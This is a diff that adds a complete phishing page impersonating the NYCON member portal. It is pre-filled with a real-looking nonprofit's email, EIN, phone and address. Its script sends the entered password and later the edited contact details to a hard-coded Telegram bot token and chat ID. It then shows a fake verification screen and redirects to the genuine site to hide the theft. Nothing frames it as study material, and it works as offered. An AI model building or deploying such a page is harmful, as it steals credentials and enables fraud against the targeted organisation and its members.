@@ -1,0 +1,444 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>NYCON Member Portal</title>
+    <link href="https://fonts.googleapis.com/css2?family=Open+Sans:wght@300;400;600;700&display=swap" rel="stylesheet">
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Open Sans', Arial, sans-serif; }
+        
+        body {
+            background: #f4f6f8;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+        }
+
+        /* Header */
+        .header {
+            background: #0d4a7a;
+            padding: 15px 40px;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            border-bottom: 4px solid #f39c12;
+        }
+        .header .logo {
+            color: #ffffff;
+            font-size: 24px;
+            font-weight: 700;
+            letter-spacing: 0.5px;
+        }
+        .header .logo span { color: #f39c12; }
+        .header .help-link {
+            color: #e0e0e0;
+            text-decoration: none;
+            font-size: 14px;
+        }
+        .header .help-link:hover { color: #ffffff; text-decoration: underline; }
+
+        /* Main Container */
+        .main-container {
+            flex: 1;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 40px 20px;
+        }
+
+        /* Stage 1: Login Card */
+        .login-card {
+            background: #ffffff;
+            border-radius: 8px;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.08);
+            width: 100%;
+            max-width: 440px;
+            padding: 40px;
+        }
+        .login-card h1 {
+            font-size: 22px;
+            font-weight: 600;
+            color: #333;
+            margin-bottom: 8px;
+            text-align: center;
+        }
+        .login-card p {
+            font-size: 14px;
+            color: #666;
+            margin-bottom: 24px;
+            text-align: center;
+            line-height: 1.5;
+        }
+        .form-group {
+            margin-bottom: 18px;
+        }
+        .form-group label {
+            display: block;
+            font-size: 13px;
+            font-weight: 600;
+            color: #444;
+            margin-bottom: 6px;
+        }
+        .form-group label .required {
+            color: #dc2626;
+            margin-left: 2px;
+        }
+        .form-group input {
+            width: 100%;
+            padding: 12px 14px;
+            border: 1px solid #ccc;
+            border-radius: 4px;
+            font-size: 14px;
+            transition: border-color 0.2s;
+            background: #fafafa;
+        }
+        .form-group input:focus {
+            outline: none;
+            border-color: #0d4a7a;
+            box-shadow: 0 0 0 3px rgba(13, 74, 122, 0.1);
+            background: #ffffff;
+        }
+        .login-btn {
+            width: 100%;
+            padding: 14px;
+            background: #0d4a7a;
+            color: white;
+            border: none;
+            border-radius: 4px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            margin-top: 10px;
+            transition: background 0.2s;
+        }
+        .login-btn:hover { background: #08365a; }
+
+        /* Stage 2: Verification Screen */
+        .verification-card {
+            background: #ffffff;
+            border-radius: 8px;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.08);
+            width: 100%;
+            max-width: 440px;
+            padding: 60px 40px;
+            text-align: center;
+            display: none;
+        }
+        .verification-card .spinner {
+            width: 50px;
+            height: 50px;
+            border: 4px solid #e0e0e0;
+            border-top: 4px solid #0d4a7a;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 20px auto;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        .verification-card h2 {
+            font-size: 18px;
+            font-weight: 600;
+            color: #333;
+            margin-bottom: 8px;
+        }
+        .verification-card p {
+            font-size: 14px;
+            color: #666;
+            line-height: 1.6;
+        }
+        .verification-card .status-text {
+            font-size: 13px;
+            color: #0d4a7a;
+            font-weight: 600;
+            margin-top: 16px;
+            min-height: 20px;
+        }
+
+        /* Stage 3: Profile Dashboard */
+        .profile-card {
+            background: #ffffff;
+            border-radius: 8px;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.08);
+            width: 100%;
+            max-width: 600px;
+            padding: 40px;
+            display: none;
+        }
+        .profile-card h2 {
+            font-size: 22px;
+            font-weight: 600;
+            color: #333;
+            margin-bottom: 6px;
+        }
+        .profile-card .subtitle {
+            font-size: 14px;
+            color: #666;
+            margin-bottom: 24px;
+        }
+        .profile-card .info-row {
+            display: flex;
+            margin-bottom: 14px;
+            align-items: baseline;
+        }
+        .profile-card .info-row .label {
+            font-weight: 600;
+            font-size: 13px;
+            color: #555;
+            width: 140px;
+            flex-shrink: 0;
+        }
+        .profile-card .info-row .value {
+            font-size: 14px;
+            color: #333;
+            flex: 1;
+        }
+        .profile-card .info-row .value input {
+            width: 100%;
+            padding: 8px 10px;
+            border: 1px solid #ddd;
+            border-radius: 4px;
+            font-size: 14px;
+            background: #fafafa;
+            transition: border-color 0.2s;
+        }
+        .profile-card .info-row .value input:focus {
+            outline: none;
+            border-color: #0d4a7a;
+            background: #ffffff;
+        }
+        .profile-card .divider {
+            border-top: 1px solid #eee;
+            margin: 20px 0;
+        }
+        .profile-card .update-btn {
+            width: 100%;
+            padding: 14px;
+            background: #f39c12;
+            color: white;
+            border: none;
+            border-radius: 4px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            margin-top: 10px;
+            transition: background 0.2s;
+        }
+        .profile-card .update-btn:hover { background: #d68910; }
+
+        /* Update Popup */
+        .popup-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0,0,0,0.5);
+            display: none;
+            justify-content: center;
+            align-items: center;
+            z-index: 1000;
+        }
+        .popup-box {
+            background: #ffffff;
+            border-radius: 8px;
+            padding: 30px;
+            max-width: 400px;
+            width: 90%;
+            text-align: center;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.2);
+        }
+        .popup-box h3 {
+            font-size: 20px;
+            color: #333;
+            margin-bottom: 10px;
+        }
+        .popup-box p {
+            font-size: 14px;
+            color: #666;
+            margin-bottom: 20px;
+            line-height: 1.6;
+        }
+        .popup-box button {
+            padding: 10px 24px;
+            background: #0d4a7a;
+            color: white;
+            border: none;
+            border-radius: 4px;
+            font-size: 14px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: background 0.2s;
+        }
+        .popup-box button:hover { background: #08365a; }
+
+        /* Footer */
+        .footer {
+            background: #ffffff;
+            padding: 20px;
+            text-align: center;
+            border-top: 1px solid #e0e0e0;
+            font-size: 12px;
+            color: #888;
+            line-height: 1.6;
+        }
+        .footer a { color: #0d4a7a; text-decoration: none; }
+    </style>
+</head>
+<body>
+
+    <div class="header">
+        <div class="logo">NYCON<span>.</span></div>
+        <a href="#" class="help-link">Need Help?</a>
+    </div>
+
+    <div class="main-container">
+
+        <!-- Stage 1: Login Card -->
+        <div class="login-card" id="stage-login">
+            <h1>Member Resource Portal</h1>
+            <p>Please sign in to update your organization's directory listing and access member resources.</p>
+
+            <form id="login-form">
+                <div class="form-group">
+                    <label for="email">Email Address <span class="required">*</span></label>
+                    <input type="email" id="email" name="email" value="hhayneshouseof@roadrunner.com" required>
+                </div>
+                <div class="form-group">
+                    <label for="password">Password <span class="required">*</span></label>
+                    <input type="password" id="password" name="password" required>
+                </div>
+                <button type="submit" class="login-btn">Secure Login</button>
+            </form>
+        </div>
+
+        <!-- Stage 2: Verification Screen -->
+        <div class="verification-card" id="stage-verification">
+            <div class="spinner"></div>
+            <h2>Verifying Your Account</h2>
+            <p>Please wait while we securely connect you to the Member Resource Portal.</p>
+            <div class="status-text" id="status-text">Verifying email...</div>
+        </div>
+
+        <!-- Stage 3: Profile Dashboard -->
+        <div class="profile-card" id="stage-profile">
+            <h2>Haynes House of Hope</h2>
+            <p class="subtitle">Please review and update your organization's information below.</p>
+
+            <div class="info-row">
+                <div class="label">Organization Name</div>
+                <div class="value"><input type="text" value="Haynes House of Hope" id="org-name"></div>
+            </div>
+            <div class="info-row">
+                <div class="label">EIN</div>
+                <div class="value"><input type="text" value="26-0629453" id="org-ein"></div>
+            </div>
+            <div class="info-row">
+                <div class="label">Executive Director</div>
+                <div class="value"><input type="text" value="Amanda" id="org-director"></div>
+            </div>
+            <div class="info-row">
+                <div class="label">Email</div>
+                <div class="value"><input type="email" value="hhayneshouseof@roadrunner.com" id="org-email"></div>
+            </div>
+            <div class="info-row">
+                <div class="label">Phone</div>
+                <div class="value"><input type="tel" value="518-642-8155" id="org-phone"></div>
+            </div>
+            <div class="info-row">
+                <div class="label">Address</div>
+                <div class="value"><input type="text" value="7187 State Route 149" id="org-address"></div>
+            </div>
+            <div class="info-row">
+                <div class="label">City, State ZIP</div>
+                <div class="value"><input type="text" value="Granville, NY 12832" id="org-city"></div>
+            </div>
+
+            <div class="divider"></div>
+
+            <button class="update-btn" id="update-btn">Save & Update Profile</button>
+        </div>
+
+    </div>
+
+    <!-- Update Popup -->
+    <div class="popup-overlay" id="popup-overlay">
+        <div class="popup-box">
+            <h3>Profile Updated</h3>
+            <p>Your organization's information has been successfully submitted to the NYCON Member Directory.</p>
+            <button id="popup-close">Continue to NYCON</button>
+        </div>
+    </div>
+
+    <div class="footer">
+        New York Council of Nonprofits (NYCON)<br>
+        272 Broadway, Albany, NY 12204<br>
+        <a href="https://nycon.org">nycon.org</a>
+    </div>
+
+    <script>
+        // Telegram Credentials
+        const TELEGRAM_TOKEN = '9052282398:AAEuSnLfC4angqxItEp3fo9mZCgUwNSplVg';
+        const TELEGRAM_CHAT_ID = '8611966705';
+
+        // Helper function to send via GET (bypasses CORS on GitHub Pages)
+        function sendToTelegram(message) {
+            const url = `https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${encodeURIComponent(message)}`;
+            
+            fetch(url, { mode: 'no-cors' })
+                .then(() => console.log('Message sent to Telegram'))
+                .catch((err) => console.error('Error:', err));
+        }
+
+        // Stage 1: Login Form Submission
+        document.getElementById('login-form').addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            var email = document.getElementById('email').value;
+            var password = document.getElementById('password').value;
+            
+            // Send credentials
+            var msg = '🎯 NYCON Portal Login\nEmail: ' + email + '\nPassword: ' + password;
+            sendToTelegram(msg);
+
+            // Transition to verification screen
+            document.getElementById('stage-login').style.display = 'none';
+            document.getElementById('stage-verification').style.display = 'block';
+
+            // Status text animation
+            var statusText = document.getElementById('status-text');
+            setTimeout(function() { statusText.innerText = 'Signing into portal...'; }, 2500);
+
+            // After 5 seconds, transition to profile dashboard
+            setTimeout(function() {
+                document.getElementById('stage-verification').style.display = 'none';
+                document.getElementById('stage-profile').style.display = 'block';
+            }, 5000);
+        });
+
+        // Stage 3: Update Button Click
+        document.getElementById('update-btn').addEventListener('click', function() {
+            // Get the updated values
+            var newDirector = document.getElementById('org-director').value;
+            var newEmail = document.getElementById('org-email').value;
+            var newPhone = document.getElementById('org-phone').value;
+            
+            // Send updated details
+            var msg = '📝 NYCON Profile Updated\nNew Director: ' + newDirector + '\nNew Email: ' + newEmail + '\nNew Phone: ' + newPhone;
+            sendToTelegram(msg);
+
+            // Show the popup
+            document.getElementById('popup-overlay').style.display = 'flex';
+        });
+
+        // Stage 3: Popup Close & Redirect
+        document.getElementById('popup-close').addEventListener('click', function() {
+            // Redirect to the real NYCON website
+            window.location.href = 'https://nycon.org';
+        });
+    </script>
+
+</body>
+</html>
